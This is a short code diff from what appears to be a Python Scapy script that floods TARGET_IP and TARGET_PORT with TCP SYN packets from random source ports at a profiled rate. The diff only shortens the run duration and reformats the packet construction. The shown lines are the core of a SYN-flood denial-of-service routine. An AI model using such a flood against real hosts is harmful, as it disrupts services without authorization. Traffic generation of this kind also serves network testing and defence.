@@ -18,7 +18,7 @@ profile = [
 ]
 
 INTERVAL = 5
-TOTAL_DURATION = 100
+TOTAL_DURATION = 20
 
 start_time = time.time()
 
@@ -47,11 +47,11 @@ while time.time() - start_time < TOTAL_DURATION:
     rate = max(1, int(rate))
 
     pkt = (
-        IP(dst=TARGET_IP)
+        IP(dst = TARGET_IP)
         / TCP(
-            sport=RandShort(),
-            dport=TARGET_PORT,
-            flags="S"
+            sport = RandShort(),
+            dport = TARGET_PORT,
+            flags = "S"
         )
     )
 
